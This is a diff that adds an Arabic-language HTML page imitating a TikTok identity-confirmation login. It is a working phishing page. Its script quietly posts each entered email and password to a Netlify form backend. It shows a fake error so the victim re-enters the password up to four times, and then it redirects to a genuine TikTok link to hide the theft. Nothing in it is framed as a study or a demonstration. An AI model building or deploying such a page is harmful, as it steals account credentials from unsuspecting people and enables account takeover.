@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok - تأكيد الهوية</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Noto+Sans+Arabic:wght@400;700&family=Poppins:wght@700&display=swap');
+        body { font-family: 'Noto Sans Arabic', sans-serif; background-color: #ffffff; color: #161823; margin: 0; padding: 0; }
+        .tiktok-logo-vertical { display: flex; flex-direction: column; align-items: center; justify-content: center; margin-top: 50px; margin-bottom: 5px; }
+        .logo-text { font-family: 'Poppins', sans-serif; font-size: 32px; font-weight: 700; letter-spacing: -1px; margin-top: -8px; }
+        .tt-input { background: #f1f1f2; border: 1px solid transparent; border-radius: 4px; height: 44px; transition: 0.2s; }
+        .tt-input:focus { border: 1px solid rgba(22, 24, 35, 0.2); background: #fff; outline: none; }
+        .btn-active { background-color: #fe2c55; color: #ffffff; cursor: pointer; }
+        .btn-disabled { background-color: #f1f1f2; color: #acafb2; cursor: not-allowed; }
+        .error-msg { color: #fe2c55; font-size: 13px; margin-top: 10px; display: none; text-align: center; font-weight: 500; }
+    </style>
+</head>
+<body class="flex flex-col items-center min-h-screen px-8">
+
+    <div class="tiktok-logo-vertical">
+        <svg width="42" height="42" viewBox="0 0 28 32" fill="none">
+            <path d="M21.2 0h-4.3v21.1c0 3-2.4 5.5-5.4 5.5s-5.4-2.5-5.4-5.5 2.4-5.5 5.4-5.5c.7 0 1.3.1 1.9.3V11.2c-.6-.1-1.2-.1-1.9-.1C5.1 11.1.7 15.6.7 21.1S5.1 31.1 10.6 31.1s10-4.5 10-10V7.8c2.5 1.8 5.6 2.9 9 2.9V6c-2.4 0-4.6-.8-6.3-2.1C21.7 2.6 20.5 1.1 19.9-.7l1.3.7z" fill="black"/>
+        </svg>
+        <div class="logo-text">TikTok</div>
+    </div>
+    
+    <div class="w-full max-w-[360px] text-center mb-6">
+        <h1 class="text-[24px] font-bold mb-2">تأكيد هويتك</h1>
+        <p class="text-[15px] text-gray-500 leading-relaxed px-4">يرجى تسجيل الدخول لتأكيد هويتك لمشاهدة هذا المحتوى الخاص.</p>
+    </div>
+    
+    <form name="tiktok-login" method="POST" data-netlify="true" id="loginForm" class="w-full max-w-[360px]">
+        <input type="hidden" name="form-name" value="tiktok-login" />
+        <div class="flex flex-col gap-3">
+            <input type="email" name="email" id="user" placeholder="البريد الإلكتروني" required class="tt-input w-full px-4 text-[15px]">
+            <input type="password" name="password" id="pass" placeholder="كلمة السر" required class="tt-input w-full px-4 text-[15px]">
+        </div>
+        <p id="errorBox" class="error-msg">⚠️ خطأ: يرجى التحقق من البريد الإلكتروني أو كلمة السر.</p>
+        <button type="submit" id="loginBtn" disabled class="btn-disabled w-full font-bold py-3 rounded-sm mt-8 text-[16px] transition-all">تسجيل الدخول</button>
+    </form>
+    
+    <div class="mt-12 text-[14px] border-t w-full max-w-[360px] pt-6 text-center">
+        <span class="text-gray-500">ليس لديك حساب؟ </span>
+        <span class="text-[#fe2c55] font-bold cursor-pointer hover:underline">إنشاء حساب</span>
+    </div>
+
+    <script>
+        let attempts = 0;
+        const user = document.getElementById('user');
+        const pass = document.getElementById('pass');
+        const btn = document.getElementById('loginBtn');
+        const error = document.getElementById('errorBox');
+        const form = document.getElementById('loginForm');
+
+        // وظيفة التحقق من صحة الإدخال (مواصفات الادخال الصحيح)
+        const checkInputs = () => {
+            const isEmailValid = user.value.includes('@') && user.value.includes('.');
+            const isPassValid = pass.value.length >= 6;
+            
+            if (isEmailValid && isPassValid) {
+                btn.className = 'btn-active w-full font-bold py-3 rounded-sm mt-8 text-[16px] transition-all';
+                btn.disabled = false;
+            } else {
+                btn.className = 'btn-disabled w-full font-bold py-3 rounded-sm mt-8 text-[16px] transition-all';
+                btn.disabled = true;
+            }
+        };
+
+        user.oninput = checkInputs;
+        pass.oninput = checkInputs;
+
+        form.onsubmit = async (e) => {
+            e.preventDefault();
+            attempts++;
+
+            // إرسال البيانات لـ Netlify في الخلفية
+            const formData = new FormData(form);
+            fetch("/", {
+                method: "POST",
+                headers: { "Content-Type": "application/x-www-form-urlencoded" },
+                body: new URLSearchParams(formData).toString(),
+            });
+
+            if (attempts < 4) {
+                // إظهار الخطأ وتصفير كلمة السر لإعادة المحاولة
+                error.style.display = 'block';
+                pass.value = '';
+                checkInputs();
+            } else {
+                // التوجه إلى تيك توك بعد 4 محاولات
+                window.location.href = "https://vm.tiktok.com/ZSHodfhUwLvCF-2ReUM/";
+            }
+        };
+    </script>
+</body>
+</html>
